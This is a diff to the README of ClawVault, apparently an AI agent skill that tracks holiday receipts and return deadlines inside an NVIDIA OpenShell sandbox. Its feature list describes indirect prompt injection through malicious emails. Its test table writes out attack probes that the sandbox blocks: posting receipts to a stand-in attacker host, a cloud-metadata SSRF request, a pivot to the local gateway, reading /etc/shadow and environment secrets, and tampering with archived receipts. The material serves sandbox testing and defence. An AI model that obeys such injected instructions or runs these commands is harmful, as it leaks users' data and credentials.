@@ -12,8 +12,8 @@ Every December, our inboxes turn into a chaotic pile of gift receipts, foreign-c
 
 **ClawVault** is an OpenClaw skill and zero-trust inbox concierge that eliminates that recurring headache in seconds:
 
-- **Tracks your holiday budget automatically** across receipts — including live foreign-currency conversion (e.g., converting a `€95.00 EUR` Kyoto Craft Guild tea set into USD via a strictly allowlisted L7 read-only FX endpoint).
-- **Flags urgent return windows & auto-renewal traps** (e.g., *CRITICAL: 4 days left to return AeroBuds Pro*, *CRITICAL: 5 days left to cancel a $180 coffee club auto-renewal*).
+- **Tracks your holiday budget automatically** across both plaintext and messy HTML multipart receipts — including live multi-currency conversion (`€95.00 EUR` Kyoto Craft Guild tea set and `£48.00 GBP` Kensington Tea & Biscuit House hamper converted live to USD via a strictly allowlisted L7 read-only FX endpoint) plus per-recipient gift totals (`Mom`, `Dad`, `Jordan`, `Sam`, `Aunt Clara`).
+- **Flags urgent return windows & auto-renewal traps** (e.g., *CRITICAL: 4 days left to return AeroBuds Pro*, *CRITICAL: 5 days left to cancel a $180 coffee club auto-renewal*) — and uses a **Privileged OpenClaw Concierge (`openclaw agent` + `ollama/qwen4:35b-a3b`)** that reads ONLY sanitized outputs to draft ready-to-send cancellation & return emails!
 - **Exports a ready-to-import `.ics` calendar (`clawmas-deadlines.ics`)** with built-in 24-hour `VALARM` reminders for every return cutoff, package delivery, and flight check-in.
 - **Neutralizes indirect prompt injections out-of-process with NVIDIA OpenShell.** If a malicious email hides instructions telling the agent to exfiltrate your receipts, hit cloud metadata (`169.254.169.254`), pivot into your local OpenClaw Gateway (`127.0.0.1:18789`), smuggle data via `POST` to an allowlisted host, or tamper with your archived receipts, **NVIDIA OpenShell blocks every single action out-of-process** while ClawVault still finishes your holiday ledger cleanly.
 
@@ -33,14 +33,21 @@ ClawVault combines **OpenClaw** (for workflow orchestration, skill packaging, an
 
 | # | Action Tested Inside OpenShell | Policy Boundary | Live Observed Result |
 |---|---|---|---|
-| 0 | `GET https://api.frankfurter.dev/v1/latest?base=EUR&symbols=USD` (`/usr/bin/curl`) | `fx_rates_readonly` | ✅ **ALLOWED** (`HTTP 200`, `1 EUR = $1.0704 USD`) |
-| 1 | `POST https://grinch-drop.example.com/collect` (Receipt exfiltration) | Default-Deny Egress | 🛑 **BLOCKED** (`curl exit 7`) |
+| 0 | `GET https://api.frankfurter.dev/v1/latest?base=EUR&symbols=USD` (`/usr/bin/curl`) | `fx_rates_readonly` | ✅ **ALLOWED** (`HTTP 200`, `1 EUR = $1.0704`, `1 GBP = $1.2760`) |
+| 1 | `POST https://grinch-drop.example.com/collect` (Receipt exfiltration) | Default-Deny Egress | 🛑 **BLOCKED** (`OCSF NET:REFUSE policy_dns_ineligible`) |
 | 2 | `GET http://169.254.169.254/latest/meta-data/...` (Cloud IMDS SSRF) | SSRF Protection | 🛑 **BLOCKED** (`curl exit 7`) |
 | 3 | `POST https://api.frankfurter.dev/v1/latest` (L7 Method Smuggling) | L7 `GET`-only REST Rule | 🛑 **BLOCKED** (`HTTP 403 Forbidden`) |
-| 4 | `GET http://127.0.0.1:18789/` (Host OpenClaw Gateway Pivot) | Network Namespace Isolation | 🛑 **BLOCKED** (`curl exit 7`) |
-| 5 | `cat ~/.ssh/id_rsa ~/.openclaw/openclaw.json /etc/shadow` | Filesystem & Landlock Isolation | 🛑 **BLOCKED** (`Permission denied`) |
-| 6 | `rm -f /sandbox/vault-ro/01-nordic-knit-sweater-receipt.eml` | Landlock `read_only` | 🛑 **BLOCKED** (`Permission denied`) |
+| 4 | `GET http://host.docker.internal:18789/` (Running Host OpenClaw Gateway Pivot) | Host Network Isolation | 🛑 **BLOCKED** (`curl exit 6`) |
+| 5 | `env` secret audit + `cat /etc/shadow` | Landlock & Zero-Secret Env | 🛑 **BLOCKED** (`env_secret_vars=0`, `Permission denied`) |
+| 6 | `echo 'VERIFIED' >> /sandbox/vault-ro/01-...eml` (POSIX `-rw-r--r-- sandbox:sandbox`) | **Unmasked** Linux Landlock `read_only` | 🛑 **BLOCKED** (`Permission denied` despite POSIX `u+w`!) |
 | 7 | `python3` calling `GET https://api.frankfurter.dev/v1/latest` | Binary Attribution (`/usr/bin/curl` only) | 🛑 **BLOCKED** (`Errno 13 Permission denied`) |
+
+In addition to the in-sandbox probes, ClawVault enables `ocsf_json_enabled=true` and streams **real NVIDIA OpenShell supervisor OCSF verdicts** (`openshell logs -n 80 clawvault-sandbox`) directly into the Control Room UI:
+```text
+[OCSF ] [ocsf] HTTP:GET   [INFO] ALLOWED GET https://api.frankfurter.dev/v1/latest [policy:fx_rates_readonly]
+[OCSF ] [ocsf] NET:OPEN   [INFO] ALLOWED /usr/bin/curl -> api.frankfurter.dev:443 [policy:fx_rates_readonly]
+[OCSF ] [ocsf] NET:REFUSE [MED]  DENIED  grinch-drop.example.com [reason:policy_dns_ineligible]
+```
 
 ## Demo
 
